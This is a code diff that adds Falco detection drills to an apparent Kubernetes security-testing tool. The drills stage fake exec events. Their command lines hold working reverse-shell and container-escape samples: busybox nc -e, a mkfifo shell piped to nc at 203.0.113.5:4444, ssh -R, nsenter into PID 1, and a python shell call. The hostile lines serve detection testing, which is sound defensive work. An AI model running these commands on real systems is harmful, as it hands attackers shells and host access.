@@ -543,6 +543,65 @@ def _stage_nc(inputs: Inputs, t: Target, ts: str) -> str:
     )
 
 
+def _stage_shape(inputs: Inputs, t: Target, ts: str, rule: str, name: str, exe: str, cmdline: str) -> str:
+    """One exec under a Falco rule of the operator's own, at Notice, read by its command line (G573-G578)."""
+    return _stage_fields(
+        inputs,
+        t,
+        ts,
+        rule,
+        {"evt.type": "execve", "proc.name": name, "proc.exepath": exe, "proc.tty": 0, "proc.cmdline": cmdline},
+    )
+
+
+def _stage_busybox(inputs: Inputs, t: Target, ts: str) -> str:
+    return _stage_shape(
+        inputs, t, ts, "kube-noob drill: busybox", "busybox", "/bin/busybox", "busybox nc -e /bin/sh 203.0.113.5 4444"
+    )
+
+
+def _stage_python(inputs: Inputs, t: Target, ts: str) -> str:
+    return _stage_shape(
+        inputs,
+        t,
+        ts,
+        "kube-noob drill: python",
+        "python3",
+        "/usr/bin/python3",
+        'python3 -c \'import os; os.system("/bin/sh")\'',
+    )
+
+
+def _stage_nsenter(inputs: Inputs, t: Target, ts: str) -> str:
+    return _stage_shape(
+        inputs, t, ts, "kube-noob drill: nsenter", "nsenter", "/usr/bin/nsenter", "nsenter -t 1 -m -u -i -n /bin/bash"
+    )
+
+
+def _stage_ssh(inputs: Inputs, t: Target, ts: str) -> str:
+    return _stage_shape(
+        inputs, t, ts, "kube-noob drill: ssh", "ssh", "/usr/bin/ssh", "ssh -R 4444:127.0.0.1:22 user@203.0.113.5"
+    )
+
+
+def _stage_pipe(inputs: Inputs, t: Target, ts: str) -> str:
+    return _stage_shape(
+        inputs,
+        t,
+        ts,
+        "kube-noob drill: pipe",
+        "sh",
+        "/bin/sh",
+        "sh -c 'rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|nc 203.0.113.5 4444'",
+    )
+
+
+def _stage_kubectl(inputs: Inputs, t: Target, ts: str) -> str:
+    return _stage_shape(
+        inputs, t, ts, "kube-noob drill: kubectl", "kubectl", "/usr/bin/kubectl", "kubectl exec -n shop web -- sh"
+    )
+
+
 def _stage_init_late(inputs: Inputs, t: Target, ts: str) -> str:
     """An exec in an init container the kubelet says had terminated a minute earlier (G572)."""
     why = _needs_tetragon(inputs)
@@ -813,6 +872,60 @@ DRILLS: tuple[Drill, ...] = (
         "give Tetragon's process_exec events, and the Pods with status.initContainerStatuses",
         _stage_init_late,
         _because("finishedAt"),
+    ),
+    Drill(
+        "busybox-handed-shell",
+        "busybox nc -e /bin/sh in the pod, under a Falco rule name of the operator's own, at Notice",
+        "G573",
+        "sensor-events",
+        "give Falco's JSON output with evt.type, proc.name, proc.cmdline and container.id",
+        _stage_busybox,
+        _because("hands a shell"),
+    ),
+    Drill(
+        "interpreter-shell",
+        "python -c that calls a shell, under a Falco rule name of the operator's own, at Notice",
+        "G574",
+        "sensor-events",
+        "give Falco's JSON output with evt.type, proc.name, proc.cmdline and container.id",
+        _stage_python,
+        _because("runs a shell"),
+    ),
+    Drill(
+        "nsenter",
+        "nsenter into another namespace from the pod, under a Falco rule name of the operator's own",
+        "G575",
+        "sensor-events",
+        "give Falco's JSON output with evt.type, proc.name, proc.cmdline and container.id",
+        _stage_nsenter,
+        _because("another namespace"),
+    ),
+    Drill(
+        "ssh-reverse",
+        "ssh -R from the pod, under a Falco rule name of the operator's own, at Notice",
+        "G576",
+        "sensor-events",
+        "give Falco's JSON output with evt.type, proc.name, proc.cmdline and container.id",
+        _stage_ssh,
+        _because("reverse tunnel"),
+    ),
+    Drill(
+        "pipe-shell",
+        "a shell in the pod whose command line pipes a shell to nc through mkfifo",
+        "G577",
+        "sensor-events",
+        "give Falco's JSON output with evt.type, proc.name, proc.cmdline and container.id",
+        _stage_pipe,
+        _because("pipes a shell"),
+    ),
+    Drill(
+        "kube-client",
+        "kubectl exec run inside the pod, under a Falco rule name of the operator's own, at Notice",
+        "G578",
+        "sensor-events",
+        "give Falco's JSON output with evt.type, proc.name, proc.cmdline and container.id",
+        _stage_kubectl,
+        _because("talks to the API"),
     ),
 )
 
